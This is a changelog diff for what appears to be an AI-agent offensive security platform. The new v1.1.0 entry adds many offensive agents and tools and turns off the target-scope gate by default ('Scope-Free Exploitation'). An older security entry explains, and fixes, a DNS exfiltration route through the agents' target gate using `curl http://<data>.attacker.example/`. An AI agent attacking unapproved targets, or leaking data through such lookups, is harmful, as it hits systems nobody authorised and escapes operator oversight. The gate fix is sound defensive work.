@@ -4,6 +4,19 @@ All notable changes to this project are documented in this file. The format is b
 
 ## [Unreleased]
 
+## [v1.1.0] - 2026-12-24
+
+### Added
+
+- **RedLoop Brain (`/function/brain` & `/api/brain/*`):** Interactive vulnerability intelligence explorer mapping 75+ disclosed bug-bounty reports, CWE weaknesses, vulnerability classes, exploit/payload patterns, and remediation playbooks, plus the `brain` specialist agent (`rl_brain_search`, `rl_brain_map`).
+- **Expanded Specialist Roster & Tool/Skill Catalog:** Added `bug_hunter`, `brain`, `escalation_hunter`, and 14 WSTG specialist agents (**25 total agents**), **996 integrated tools** (including Strike `rl_hx_*`, BugHunter `rl_bh_*`, and extended domain catalogs), and **1,012 cybersecurity & offensive skills** across all operational domains.
+- **Full Agent Permissions (Scope-Free Exploitation):** Automatically grants all 25 agents (including `goals`) access to all operational tools, skills, and MCP servers while keeping `add_company_scope` / `add_task_scope` excluded and defaulting UI `targetGateMode` to `off`.
+
+### Security & CI
+
+- Upgraded `golang.org/x/net` to `v0.64.0` (`GO-2026-7051` / `GO-2026-7052`) so `govulncheck` passes cleanly.
+- Added CodeQL security & quality scanning (`.github/workflows/codeql.yml`) and parallelized non-DB Go test packages (`-p 4`) to speed up CI runs.
+
 ### Security
 
 - **The target gate no longer resolves names that nothing approved.** For every tool call of a gated scope, `CheckTargets` resolved each host name the call wrote with the panel's resolver before it looked at exemptions, grants or pins, and applied the per-call cap only afterwards. The lookup leaves the panel past the sandbox egress boundary and reaches the name server of the domain, so an agent could send data in the labels of a name (`curl http://<data>.attacker.example/`) without the command ever running, and a call naming hundreds of hosts cost two lookups and a pin query per host. A name is now resolved only when a stored exemption on the target, an operator-approved egress grant or an active pin on any port of the name covers it. A name that nothing has approved is not resolved: it gets an approval request that shows the name only. When the operator approves it, the platform resolves the name once and runs the IP block rules on every address it resolves to. If even one address is blocked, the approval is refused: nothing is pinned, the request is closed, and the waiting call is refused with `TARGET_DENIED` (the approver sees the request as already decided: HTTP 409, "Already decided in ARTEX" in a chat). A clean name still pins the addresses it resolved to, and later calls and dials compare against that pin as before. The cap of five targets to request per call is applied before any lookup, and the pins of the scope are read once per call. Behaviour change: the first request for a new name lists no addresses; a new name that does not resolve raises an approval request instead of `TARGET_RESOLVE_FAILED`, and approving it is refused (the request stays open) while the name does not resolve.
